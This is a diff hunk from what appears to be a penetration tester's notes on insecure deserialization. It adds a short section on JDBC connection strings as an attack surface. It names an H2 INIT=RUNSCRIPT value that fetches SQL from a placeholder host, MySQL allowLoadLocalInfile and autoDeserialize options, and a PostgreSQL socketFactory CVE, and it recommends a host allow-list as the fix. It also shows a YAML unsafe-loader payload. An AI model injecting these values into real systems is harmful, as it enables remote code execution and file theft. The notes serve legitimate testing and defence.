@@ -107,3 +107,8 @@ YAML with an unsafe loader: `!!python/object/apply:time.sleep [5]`. Model files 
 
 - https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Deserialization
 - https://portswigger.net/web-security/deserialization
+
+## Also: connection strings, models
+- "Test connection" and JDBC addresses are code too: H2 INIT=RUNSCRIPT FROM 'http://YOURS/x.sql', MySQL allowLoadLocalInfile and autoDeserialize, PostgreSQL socketFactory (CVE-2022-21724). First an address of yours:
+  does it call, and with which password? An allow-list of hosts and options is the fix, escaping is none.
+- Model files: model-files.
